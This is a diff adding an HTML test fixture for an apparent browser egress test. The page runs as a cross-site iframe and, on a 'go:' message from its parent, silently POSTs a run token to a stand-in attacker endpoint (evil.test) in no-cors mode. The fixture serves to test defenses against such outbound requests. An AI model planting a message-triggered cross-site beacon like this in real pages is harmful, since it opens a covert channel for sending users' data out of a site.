@@ -1,0 +1,12 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>trial egress: cross-site frame</title>
+<!-- WP-A fixture: served from another site (other.test), so it lives in its own process (OOPIF). A message from the parent makes it fetch evil.test. -->
+<body>
+<script>
+const R = new URLSearchParams(location.search).get('r') || 'x';
+window.addEventListener('message', e => {
+  if (String(e.data).startsWith('go:')) fetch('{{E}}/c/oopif?n=' + R + '-oopif', { method: 'POST', body: 'f=' + R, mode: 'no-cors' }).catch(() => {});
+});
+</script>
+</body>
